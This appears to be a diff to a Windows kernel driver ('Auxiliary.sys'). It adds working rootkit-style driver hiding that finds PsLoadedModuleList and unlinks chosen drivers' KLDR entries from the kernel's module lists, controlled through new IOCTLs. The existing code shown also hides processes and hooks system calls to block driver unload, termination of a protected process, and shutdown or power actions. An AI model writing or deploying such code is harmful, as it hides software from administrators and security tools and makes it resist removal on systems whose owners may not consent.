@@ -1212,6 +1212,390 @@ static VOID AuxShutdownProcessHiding(VOID)
     g_HiddenProcessesInitialized = FALSE;
 }
 
+
+/* ============================================================
+ *  DKOM driver hiding (PsLoadedModuleList / KLDR_DATA_TABLE_ENTRY)
+ *
+ *  Entries are unlinked from the load-order / memory-order /
+ *  initialization-order lists without rewriting the hidden node's
+ *  own Flink/Blink to itself, so an enumerator that already holds the
+ *  node can still advance to a live neighbour.  Records are restored
+ *  in reverse hide order during SET_QUITTING and DriverUnload.
+ * ============================================================ */
+typedef struct _AUX_KLDR_ENTRY
+{
+    LIST_ENTRY InLoadOrderLinks;              /* 0x00 */
+    LIST_ENTRY InMemoryOrderLinks;            /* 0x10 */
+    LIST_ENTRY InInitializationOrderLinks;    /* 0x20 */
+    PVOID      DllBase;                       /* 0x30 */
+    PVOID      EntryPoint;                    /* 0x38 */
+    ULONG      SizeOfImage;                   /* 0x40 */
+    ULONG      Padding;                       /* 0x44 */
+    UNICODE_STRING FullDllName;               /* 0x48 */
+    UNICODE_STRING BaseDllName;               /* 0x58 */
+} AUX_KLDR_ENTRY, *PAUX_KLDR_ENTRY;
+
+typedef struct _AUX_HIDDEN_DRIVER
+{
+    struct _AUX_HIDDEN_DRIVER *Next;
+    PAUX_KLDR_ENTRY Entry;
+    LIST_ENTRY Saved[3];
+    BOOLEAN Hidden;
+} AUX_HIDDEN_DRIVER, *PAUX_HIDDEN_DRIVER;
+
+static ERESOURCE g_HiddenDriversResource;
+static BOOLEAN g_HiddenDriversInitialized = FALSE;
+static PAUX_HIDDEN_DRIVER g_HiddenDrivers = NULL;
+static PLIST_ENTRY g_PsLoadedModuleList = NULL;
+
+static VOID AuxLockHiddenDrivers(VOID)
+{
+    KeEnterCriticalRegion();
+    ExAcquireResourceExclusiveLite(&g_HiddenDriversResource, TRUE);
+}
+static VOID AuxUnlockHiddenDrivers(VOID)
+{
+    ExReleaseResourceLite(&g_HiddenDriversResource);
+    KeLeaveCriticalRegion();
+}
+
+static BOOLEAN AuxKernelListLooksValid(PLIST_ENTRY Head)
+{
+    BOOLEAN ok = FALSE;
+    if (!Head || ((ULONG_PTR)Head >> 48) != 0xFFFF)
+        return FALSE;
+    __try
+    {
+        PLIST_ENTRY first = Head->Flink;
+        if (first && ((ULONG_PTR)first >> 48) == 0xFFFF && (ULONG_PTR)first % sizeof(PVOID) == 0)
+        {
+            PAUX_KLDR_ENTRY entry = (PAUX_KLDR_ENTRY)first;
+            if (entry->InLoadOrderLinks.Blink == Head &&
+                entry->DllBase == (PVOID)g_NtBase)
+                ok = TRUE;
+        }
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER)
+    {
+        ok = FALSE;
+    }
+    return ok;
+}
+
+static PLIST_ENTRY AuxFindLoadedModuleList(VOID)
+{
+    if (g_PsLoadedModuleList)
+        return g_PsLoadedModuleList;
+
+    /* Fast path: some Windows builds export PsLoadedModuleList as data. */
+    UNICODE_STRING name;
+    RtlInitUnicodeString(&name, L"PsLoadedModuleList");
+    PVOID exported = MmGetSystemRoutineAddress(&name);
+    if (exported && AuxKernelListLooksValid((PLIST_ENTRY)exported))
+    {
+        g_PsLoadedModuleList = (PLIST_ENTRY)exported;
+        return g_PsLoadedModuleList;
+    }
+
+    if (!g_NtBase || !g_NtSize)
+    {
+        ULONG ntSize = 0;
+        ULONG_PTR ntBase = 0;
+        if (AuxGetNtoskrnlRange(&ntBase, &ntSize))
+        {
+            g_NtBase = ntBase;
+            g_NtSize = ntSize;
+        }
+    }
+    if (!g_NtBase || !g_NtSize)
+        return NULL;
+
+    /* Fallback: scan writable ntoskrnl sections for the circular list head
+     * whose first KLDR entry has DllBase == kernel base. */
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)g_NtBase;
+    __try
+    {
+        if (dos->e_magic != IMAGE_DOS_SIGNATURE)
+            return NULL;
+        PIMAGE_NT_HEADERS64 nt = (PIMAGE_NT_HEADERS64)(g_NtBase + dos->e_lfanew);
+        if (nt->Signature != IMAGE_NT_SIGNATURE)
+            return NULL;
+        PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+        for (USHORT i = 0; i < nt->FileHeader.NumberOfSections; i++)
+        {
+            if (!(sec[i].Characteristics & IMAGE_SCN_MEM_WRITE))
+                continue;
+            ULONG_PTR start = g_NtBase + sec[i].VirtualAddress;
+            ULONG_PTR end = start + sec[i].Misc.VirtualSize;
+            for (ULONG_PTR addr = start; addr + sizeof(LIST_ENTRY) <= end; addr += sizeof(PVOID))
+            {
+                PLIST_ENTRY head = (PLIST_ENTRY)addr;
+                __try
+                {
+                    PLIST_ENTRY flink = head->Flink;
+                    PLIST_ENTRY blink = head->Blink;
+                    if (((ULONG_PTR)flink >> 48) != 0xFFFF || ((ULONG_PTR)blink >> 48) != 0xFFFF)
+                        continue;
+                    if (((ULONG_PTR)flink % sizeof(PVOID)) != 0)
+                        continue;
+                    if (flink->Blink != head || blink->Flink != head)
+                        continue;
+                    PAUX_KLDR_ENTRY entry = (PAUX_KLDR_ENTRY)flink;
+                    if (entry->DllBase == (PVOID)g_NtBase)
+                    {
+                        g_PsLoadedModuleList = head;
+                        return g_PsLoadedModuleList;
+                    }
+                }
+                __except (EXCEPTION_EXECUTE_HANDLER)
+                {
+                    continue;
+                }
+            }
+        }
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER)
+    {
+        g_PsLoadedModuleList = NULL;
+    }
+    return g_PsLoadedModuleList;
+}
+
+static BOOLEAN AuxWideEqualsNoCase(const WCHAR *a, const WCHAR *b, USHORT count)
+{
+    for (USHORT i = 0; i < count; i++)
+    {
+        WCHAR x = a[i], y = b[i];
+        if (x >= L'A' && x <= L'Z') x += 32;
+        if (y >= L'A' && y <= L'Z') y += 32;
+        if (x != y) return FALSE;
+    }
+    return TRUE;
+}
+
+static BOOLEAN AuxWideNameMatches(PCUNICODE_STRING Name, PCWSTR Target)
+{
+    BOOLEAN matched = FALSE;
+    if (!Name || !Target || !Name->Buffer || Name->Length == 0 || Name->Length > 512)
+        return FALSE;
+    USHORT nameChars = Name->Length / sizeof(WCHAR);
+    USHORT targetChars = 0;
+    while (Target[targetChars] && targetChars < 128) targetChars++;
+    /* Strip a trailing .sys from both sides for comparison. */
+    if (nameChars >= 4 && AuxWideEqualsNoCase(Name->Buffer + nameChars - 4, L".sys", 4))
+        nameChars -= 4;
+    if (targetChars >= 4 && AuxWideEqualsNoCase(Target + targetChars - 4, L".sys", 4))
+        targetChars -= 4;
+    if (nameChars != targetChars)
+        return FALSE;
+    __try
+    {
+        matched = TRUE;
+        for (USHORT i = 0; i < nameChars; i++)
+        {
+            WCHAR a = Name->Buffer[i];
+            WCHAR b = Target[i];
+            if (a >= L'A' && a <= L'Z') a += 32;
+            if (b >= L'A' && b <= L'Z') b += 32;
+            if (a != b) { matched = FALSE; break; }
+        }
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) { matched = FALSE; }
+    return matched;
+}
+
+static VOID AuxUnlinkDriverLink(PLIST_ENTRY Link, PLIST_ENTRY Saved)
+{
+    if (Saved)
+        *Saved = *Link;
+    PLIST_ENTRY prev = Link->Blink;
+    PLIST_ENTRY next = Link->Flink;
+    if (prev && next && prev->Flink == Link && next->Blink == Link)
+    {
+        prev->Flink = next;
+        next->Blink = prev;
+    }
+    /* Leave Link->Flink/Blink intact: a concurrent enumerator holding this
+     * node can still advance to a live neighbour instead of spinning on it. */
+}
+
+static VOID AuxRelinkDriverLink(PLIST_ENTRY Link, PLIST_ENTRY Saved)
+{
+    PLIST_ENTRY prev = Saved->Blink;
+    PLIST_ENTRY next = Saved->Flink;
+    if (!prev || !next)
+        return;
+    __try
+    {
+        if (prev->Flink == next && next->Blink == prev)
+        {
+            prev->Flink = Link;
+            next->Blink = Link;
+            Link->Blink = prev;
+            Link->Flink = next;
+            return;
+        }
+        /* A neighbour may have been unloaded while we were hidden. Insert
+         * after the saved predecessor if possible, otherwise before saved next. */
+        PLIST_ENTRY after = prev->Flink;
+        if (after)
+        {
+            prev->Flink = Link;
+            Link->Blink = prev;
+            Link->Flink = after;
+            after->Blink = Link;
+        }
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) { }
+}
+
+static NTSTATUS AuxHideDriver(PCWSTR TargetName)
+{
+    if (!TargetName || !TargetName[0])
+        return STATUS_INVALID_PARAMETER;
+    if (!g_HiddenDriversInitialized)
+        return STATUS_NOT_SUPPORTED;
+    PLIST_ENTRY head = AuxFindLoadedModuleList();
+    if (!head)
+        return STATUS_NOT_FOUND;
+
+    NTSTATUS status = STATUS_NOT_FOUND;
+    AuxLockHiddenDrivers();
+    for (PAUX_HIDDEN_DRIVER existing = g_HiddenDrivers; existing; existing = existing->Next)
+    {
+        if (existing->Hidden && existing->Entry && AuxWideNameMatches(&existing->Entry->BaseDllName, TargetName))
+        {
+            status = STATUS_SUCCESS;
+            goto Exit;
+        }
+    }
+    /* Iterate load-order list (safe if an earlier driver was already unlinked). */
+    PLIST_ENTRY link = NULL;
+    __try { link = head->Flink; } __except (EXCEPTION_EXECUTE_HANDLER) { link = NULL; }
+    while (link && link != head)
+    {
+        PLIST_ENTRY next = NULL;
+        __try { next = link->Flink; } __except (EXCEPTION_EXECUTE_HANDLER) { next = NULL; }
+        PAUX_KLDR_ENTRY entry = (PAUX_KLDR_ENTRY)link;
+        BOOLEAN match = FALSE;
+        __try { match = AuxWideNameMatches(&entry->BaseDllName, TargetName); }
+        __except (EXCEPTION_EXECUTE_HANDLER) { match = FALSE; }
+        if (match)
+        {
+            PAUX_HIDDEN_DRIVER rec = (PAUX_HIDDEN_DRIVER)ExAllocatePoolWithTag(
+                NonPagedPool, sizeof(AUX_HIDDEN_DRIVER), 'AuxD');
+            if (!rec)
+            {
+                status = STATUS_INSUFFICIENT_RESOURCES;
+                goto Exit;
+            }
+            RtlZeroMemory(rec, sizeof(*rec));
+            rec->Entry = entry;
+            rec->Hidden = TRUE;
+            __try
+            {
+                AuxUnlinkDriverLink(&entry->InLoadOrderLinks, &rec->Saved[0]);
+                AuxUnlinkDriverLink(&entry->InMemoryOrderLinks, &rec->Saved[1]);
+                AuxUnlinkDriverLink(&entry->InInitializationOrderLinks, &rec->Saved[2]);
+                status = STATUS_SUCCESS;
+            }
+            __except (EXCEPTION_EXECUTE_HANDLER)
+            {
+                status = GetExceptionCode();
+            }
+            if (NT_SUCCESS(status))
+            {
+                /* Insert at head: restore walks from head, giving LIFO order. */
+                rec->Next = g_HiddenDrivers;
+                g_HiddenDrivers = rec;
+            }
+            else
+            {
+                ExFreePoolWithTag(rec, 'AuxD');
+            }
+            break;
+        }
+        link = next;
+    }
+Exit:
+    AuxUnlockHiddenDrivers();
+    return status;
+}
+
+static VOID AuxRestoreAllHiddenDriversLocked(VOID)
+{
+    PAUX_HIDDEN_DRIVER rec = g_HiddenDrivers;
+    g_HiddenDrivers = NULL;
+    while (rec)
+    {
+        PAUX_HIDDEN_DRIVER next = rec->Next;
+        if (rec->Hidden && rec->Entry)
+        {
+            __try
+            {
+                AuxRelinkDriverLink(&rec->Entry->InLoadOrderLinks, &rec->Saved[0]);
+                AuxRelinkDriverLink(&rec->Entry->InMemoryOrderLinks, &rec->Saved[1]);
+                AuxRelinkDriverLink(&rec->Entry->InInitializationOrderLinks, &rec->Saved[2]);
+            }
+            __except (EXCEPTION_EXECUTE_HANDLER) { }
+        }
+        ExFreePoolWithTag(rec, 'AuxD');
+        rec = next;
+    }
+}
+
+static VOID AuxRestoreHiddenDrivers(VOID)
+{
+    if (!g_HiddenDriversInitialized)
+        return;
+    AuxLockHiddenDrivers();
+    AuxRestoreAllHiddenDriversLocked();
+    AuxUnlockHiddenDrivers();
+}
+
+static NTSTATUS AuxUnhideDriver(PCWSTR TargetName)
+{
+    if (!TargetName || !TargetName[0] || !g_HiddenDriversInitialized)
+        return STATUS_INVALID_PARAMETER;
+    NTSTATUS status = STATUS_NOT_FOUND;
+    AuxLockHiddenDrivers();
+    PAUX_HIDDEN_DRIVER *link = &g_HiddenDrivers;
+    while (*link)
+    {
+        PAUX_HIDDEN_DRIVER rec = *link;
+        if (rec->Entry && AuxWideNameMatches(&rec->Entry->BaseDllName, TargetName))
+        {
+            if (rec->Hidden)
+            {
+                __try
+                {
+                    AuxRelinkDriverLink(&rec->Entry->InLoadOrderLinks, &rec->Saved[0]);
+                    AuxRelinkDriverLink(&rec->Entry->InMemoryOrderLinks, &rec->Saved[1]);
+                    AuxRelinkDriverLink(&rec->Entry->InInitializationOrderLinks, &rec->Saved[2]);
+                }
+                __except (EXCEPTION_EXECUTE_HANDLER) { }
+            }
+            *link = rec->Next;
+            ExFreePoolWithTag(rec, 'AuxD');
+            status = STATUS_SUCCESS;
+            break;
+        }
+        link = &rec->Next;
+    }
+    AuxUnlockHiddenDrivers();
+    return status;
+}
+
+static VOID AuxShutdownDriverHiding(VOID)
+{
+    if (!g_HiddenDriversInitialized)
+        return;
+    AuxRestoreHiddenDrivers();
+    ExDeleteResourceLite(&g_HiddenDriversResource);
+    g_HiddenDriversInitialized = FALSE;
+    g_PsLoadedModuleList = NULL;
+}
+
 static bool AuxUnloadNameMatchesOwnDriver(PUNICODE_STRING DriverServiceName)
 {
     USHORT len = 0;
@@ -1278,14 +1662,12 @@ static NTSTATUS NTAPI FakeNtUnloadDriver(PUNICODE_STRING DriverServiceName)
         {
             DbgPrintEx(0, 0, "[Auxiliary] Deferring self unload: stopping hook first\n");
             KHook::Stop();
-            InterlockedIncrement(&g_BlockedCount);
             return STATUS_RETRY;
         }
         return ((NtUnloadDriver_t)g_OriginalNtUnloadDriver)(DriverServiceName);
     }
     if (ownDriver)
     {
-        InterlockedIncrement(&g_BlockedCount);
         DbgPrintEx(0, 0, "[Auxiliary] Blocked NtUnloadDriver\n");
         return STATUS_ACCESS_DENIED;
     }
@@ -1315,7 +1697,6 @@ static NTSTATUS NTAPI FakeNtTerminateProcess(HANDLE ProcessHandle, NTSTATUS Exit
             ObDereferenceObject(pProcess);
             if (targetPid == g_BgSrvPid)
             {
-                InterlockedIncrement(&g_BlockedCount);
                 DbgPrintEx(0, 0, "[Auxiliary] Blocked NtTerminateProcess on BgSrv (PID=%p)\n", g_BgSrvPid);
                 return STATUS_ACCESS_DENIED;
             }
@@ -1355,8 +1736,11 @@ static NTSTATUS NTAPI FakeNtInitiatePowerAction(
         return ((NtInitiatePowerAction_t)g_OriginalNtInitiatePowerAction)(
             Action, MinSystemState, Flags, Asynchronous);
     }
-    InterlockedIncrement(&g_BlockedCount);
-    DbgPrintEx(0, 0, "[Auxiliary] Blocked NtInitiatePowerAction\n");
+    /* Only count shutdown-class power actions as blocked shutdown attempts.
+     * Sleep/hibernate calls are still blocked, but must not inflate Blocked. */
+    if ((ULONG)Action >= 16)
+        InterlockedIncrement(&g_BlockedCount);
+    DbgPrintEx(0, 0, "[Auxiliary] Blocked NtInitiatePowerAction (action=%lu)\n", (ULONG)Action);
     return STATUS_ACCESS_DENIED;
 }
 
@@ -1533,6 +1917,8 @@ static NTSTATUS AuxIoctlDispatch(PDEVICE_OBJECT DeviceObject, PIRP Irp)
             break;
         }
         g_Quitting = true;
+        /* Restore driver-list links before the client unloads GSH/Auxiliary. */
+        AuxRestoreHiddenDrivers();
         DbgPrintEx(0, 0, "[Auxiliary] QUITTING state set - all blocks disabled\n");
         break;
     }
@@ -1683,6 +2069,28 @@ static NTSTATUS AuxIoctlDispatch(PDEVICE_OBJECT DeviceObject, PIRP Irp)
         break;
     }
 
+    case IOCTL_AUX_HIDE_DRIVER:
+    case IOCTL_AUX_UNHIDE_DRIVER:
+    {
+        if (irpSp->Parameters.DeviceIoControl.InputBufferLength >= sizeof(AUX_HIDE_DRIVER_INPUT))
+        {
+            AUX_HIDE_DRIVER_INPUT input;
+            PAUX_HIDE_DRIVER_INPUT pIn = (PAUX_HIDE_DRIVER_INPUT)Irp->AssociatedIrp.SystemBuffer;
+            RtlZeroMemory(&input, sizeof(input));
+            for (ULONG i = 0; i < 63 && pIn->Name[i]; i++)
+                input.Name[i] = pIn->Name[i];
+            if (irpSp->Parameters.DeviceIoControl.IoControlCode == IOCTL_AUX_HIDE_DRIVER)
+                status = AuxHideDriver(input.Name);
+            else
+                status = AuxUnhideDriver(input.Name);
+        }
+        else
+        {
+            status = STATUS_BUFFER_TOO_SMALL;
+        }
+        break;
+    }
+
     default:
         status = STATUS_INVALID_DEVICE_REQUEST;
         break;
@@ -1716,8 +2124,9 @@ VOID DriverUnload(PDRIVER_OBJECT driver)
     RecordUnloadStage(1);
     DbgPrintEx(0, 0, "[Auxiliary] Unloading Auxiliary.sys\n");
 
-    /* Restore hidden processes before unregistering their exit callback. */
+    /* Restore hidden processes and drivers before tearing down lists. */
     AuxShutdownProcessHiding();
+    AuxShutdownDriverHiding();
 
     /* 停止 InfinityHook */
     KHook::Stop();
@@ -1801,6 +2210,10 @@ DriverEntry(
     if (!NT_SUCCESS(status))
         goto InitializationFailed;
     g_HiddenProcessesInitialized = TRUE;
+    status = ExInitializeResourceLite(&g_HiddenDriversResource);
+    if (!NT_SUCCESS(status))
+        goto InitializationFailed;
+    g_HiddenDriversInitialized = TRUE;
     status = PsSetCreateProcessNotifyRoutine(AuxProcessNotify, FALSE);
     if (!NT_SUCCESS(status))
         goto InitializationFailed;
@@ -1838,6 +2251,7 @@ DriverEntry(
 
 InitializationFailed:
     AuxShutdownProcessHiding();
+    AuxShutdownDriverHiding();
     IoDeleteSymbolicLink(&g_DosDeviceName);
     IoDeleteDevice(g_DeviceObject);
     return status;
